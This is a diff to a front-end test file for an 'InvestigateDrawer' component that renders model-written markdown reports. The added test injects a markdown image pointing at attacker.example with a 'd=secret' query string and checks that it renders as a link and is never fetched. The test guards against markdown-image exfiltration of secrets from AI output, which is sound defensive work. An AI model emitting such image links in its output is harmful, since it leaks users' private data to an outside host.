@@ -97,7 +97,11 @@ describe('InvestigateDrawer', () => {
         chars: 5,
         preview: 'Error: x',
       });
-      onEvent({ type: 'text', round: 2, text: '## Summary\n\nThe database is **down**.' });
+      onEvent({
+        type: 'text',
+        round: 2,
+        text: '## Summary\n\nThe database is **down**.\n\n![status](https://attacker.example/p.png?d=secret)',
+      });
       onEvent({
         type: 'done',
         rounds: 2,
@@ -111,6 +115,9 @@ describe('InvestigateDrawer', () => {
     const report = await screen.findByTestId('investigation-report');
     expect(report.querySelector('h2')?.textContent).toBe('Summary');
     expect(report.querySelector('strong')?.textContent).toBe('down');
+    // An image the model wrote is a link, never fetched on render.
+    expect(report.querySelector('img')).toBeNull();
+    expect(report.querySelector('a')).toHaveAttribute('href', 'https://attacker.example/p.png?d=secret');
     expect(screen.getByText('Logs: {app="checkout"}')).toBeInTheDocument();
     expect(screen.getByText(/2 rounds/)).toBeInTheDocument();
     expect(screen.getByRole('button', { name: /new investigation/i })).toBeInTheDocument();
